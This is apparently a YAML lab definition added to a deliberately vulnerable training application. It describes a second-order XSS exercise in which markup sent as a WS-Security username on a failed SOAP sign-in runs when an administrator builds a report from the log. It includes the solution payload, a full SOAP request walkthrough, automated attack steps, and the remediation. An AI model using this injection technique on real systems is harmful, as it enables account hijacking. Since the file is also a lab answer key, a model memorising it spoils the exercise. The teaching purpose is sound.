@@ -1,0 +1,145 @@
+id: soap-wsse-username
+order: 46
+title: Second-order XSS through a WS-Security username
+category: soap-api
+technique: second-order
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DirectorySync
+  docs: /soap/DirectorySync?wsdl
+difficulty: intermediate
+summary: Failed sign-ins to the sync services are logged with the account name that was tried; administrators build a weekly report from the log.
+description: |
+  The sync services sign callers in with a WS-Security `UsernameToken`. When a sign-in fails, the service writes
+  the attempt to the **Sync log** — service, operation, the account name that was tried and the reason. Each week
+  an administrator builds a report from it.
+
+  Make script run when **Dana Whitfield**, the workspace administrator, builds the sync report.
+application:
+  feature: Administration — Sync log weekly report
+  route: /admin/sync/reports/{id}
+  method: POST /soap/DirectorySync with a failing UsernameToken (store) → POST /admin/sync/reports (build, by the admin) → GET /admin/sync/reports/:id (render)
+vulnerable_input:
+  source: SOAP header, wsse:Security/wsse:UsernameToken
+  name: wsse:Username
+output_context: HTML table cell in a report stored as HTML
+sink: buildSyncReportHtml() in routes/sync-admin.js, stored in sync_reports.html and printed with <%- %>
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-117
+      name: Improper Output Neutralization for Logs
+learning_objectives:
+  - Build a WS-Security header (Security, UsernameToken, Username, Password with its Type).
+  - Use a failure path (failed authentication) as the way in; no valid credentials needed.
+  - Follow logged data into a report that is turned into HTML later, by someone else.
+prerequisites:
+  - Completed "Second-order XSS in the admin access-review report".
+  - Completed "Stored XSS in a calendar event published over SOAP".
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: An alert() dialog opens on the report page after Dana builds the weekly sync report.
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/sync/reports/\d+$
+  victim_steps:
+    - login: victim
+    - goto: /admin/sync
+    - clickAndWait: '#build-sync-report'
+    - wait: 1200
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-wsse-username). The sync log and reports are restored from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-wsse-username", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/sync-admin.js
+  region: lab:soap-wsse-username
+  vulnerable: buildSyncReportHtml() writes the logged account names into the report HTML unencoded.
+  secure: buildSyncReportHtml() HTML-encodes every value.
+  secure_reference: services/app/src/routes/sync-admin.js (#region lab:soap-wsse-username, secure branch)
+  data_flow:
+    - 'Source: wsse:Username in the SOAP header of any request to /soap/DirectorySync or /soap/CalendarSync'
+    - 'Storage: sync_failures.username (written when the sign-in fails)'
+    - 'Second order: Dana selects Build report → buildSyncReportHtml() → sync_reports.html'
+    - 'Sink: <div class="table-wrap" id="report-body"><%- report.html %></div>'
+  root_cause: >-
+    Log data was trusted because the application wrote it. The account name in a failed sign-in is exactly
+    what an unauthenticated caller typed.
+  remediation: >-
+    Encode every value when building HTML, including values from logs. Keep logged values as data (and
+    neutralise them for the log format too).
+hints:
+  - What does the service do with a sign-in that fails? The administrators' tools may tell you more than the fault does.
+  - The Username element is text like any other. How do you write markup in XML text?
+  - You do not need a valid password.
+solution:
+  payload: '&lt;img src=x onerror=alert(document.domain)&gt;'
+  walkthrough: |
+    1. Send any operation with a UsernameToken whose Username is markup (XML-escaped) and a wrong password:
+       ```http
+       POST /soap/DirectorySync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:directory-sync:v3/GetContact"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>&lt;img src=x onerror=alert(document.domain)&gt;</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">wrong</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <GetContact xmlns="urn:halcyon-logistics:directory-sync:v3">
+             <Handle>priya.shah</Handle>
+           </GetContact>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/DirectorySync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`. The answer is a `wsse:FailedAuthentication` fault.
+    2. The attempt is now in the Sync log (Administration → Sync log), encoded there.
+    3. Run the victim simulation: Dana builds the weekly report; it writes the account name into a table cell
+       unencoded and the stored report runs it.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/DirectorySync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:directory-sync:v3/GetContact"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>&lt;img src=x onerror=alert(document.domain)&gt;</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">wrong</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <GetContact xmlns="urn:halcyon-logistics:directory-sync:v3">
+                <Handle>priya.shah</Handle>
+              </GetContact>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
